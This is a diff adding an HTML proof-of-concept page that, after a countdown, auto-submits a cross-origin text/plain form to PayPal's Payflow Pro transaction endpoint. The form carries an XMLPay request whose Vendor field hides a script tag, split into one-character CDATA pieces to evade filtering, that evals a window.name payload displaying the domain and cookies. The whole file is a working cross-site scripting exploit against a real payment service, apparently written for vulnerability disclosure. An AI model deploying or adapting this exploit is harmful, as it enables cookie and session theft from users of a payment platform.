@@ -1,0 +1,19 @@
+<!doctype html><html><head><meta charset="utf-8"><title>PoC</title>
+<style>html,body{height:100%;margin:0}body{display:flex;align-items:center;justify-content:center;
+background:#111;color:#fff;font:700 140px/1 system-ui,sans-serif}</style></head>
+<body><div id="c">3</div>
+<script>
+var P1="<?xml version=\"1.0\"?><XMLPayRequest version=\"2.0\"><RequestData><Vendor><![CDATA[<]]><![CDATA[s]]><![CDATA[c]]><![CDATA[r]]><![CDATA[i]]><![CDATA[p]]><![CDATA[t]]><![CDATA[ ]]><![CDATA[x]]><![CDATA[m]]><![CDATA[l]]><![CDATA[n]]><![CDATA[s]]><![CDATA[=]]><![CDATA[\"]]><![CDATA[h]]><![CDATA[t]]><![CDATA[t]]><![CDATA[p]]><![CDATA[:]]><![CDATA[/]]><![CDATA[/]]><![CDATA[w]]><![CDATA[w]]><![CDATA[w]]><![CDATA[.]]><![CDATA[w]]><![CDATA[3]]><![CDATA[.]]><![CDATA[o]]><![CDATA[r]]><![CDATA[g]]><![CDATA[/]]><![CDATA[1]]><![CDATA[9]]><![CDATA[9]]><![CDATA[9]]><![CDATA[/]]><![CDATA[x]]><![CDATA[h]]><![CDATA[t]]><![CDATA[m]]><![CDATA[l]]><![CDATA[\"]]><![CDATA[>]]><![CDATA[e]]><![CDATA[v]]><![CDATA[a]]><![CDATA[l]]><![CDATA[(]]><![CDATA[n]]><![CDATA[a]]><![CDATA[m]]><![CDATA[e]]><![CDATA[)]]><![CDATA[<]]><![CDATA[/]]><![CDATA[s]]><![CDATA[c]]><![CDATA[r]]><![CDATA[i]]><![CDATA[p]]><![CDATA[t]]><![CDATA[>]]></Vendor><Partner>PP</Partner><Transactions><Transaction Id=\"T1\"><Sale><PayData><Invoice><TotalAmt Currency=\"USD\">1.00</TotalAmt></Invoice><Tender><Card><CardNum>4111111111111111</CardNum><ExpDate>203012</ExpDate></Card></Tender></PayData></Sale></Transaction></Transactions></RequestData><RequestAuth><UserPass><User>U</User><Password>P",P2="W</Password></UserPass></RequestAuth></XMLPayRequest>",NAME="alert(document.domain+'\\n\\n'+document.cookie)";
+var n=3,el=document.getElementById('c');
+var t=setInterval(function(){
+  n--; el.textContent=n>0?n:'';
+  if(n<=0){ clearInterval(t);
+    window.name=NAME;
+    var f=document.createElement('form');
+    f.method='POST'; f.action='https://payflowpro.paypal.com/transaction';
+    f.enctype='text/plain'; f.target=NAME;
+    var i=document.createElement('input'); i.name=P1; i.value=P2; f.appendChild(i);
+    document.body.appendChild(f); f.submit();
+  }
+},1000);
+</script></body></html>
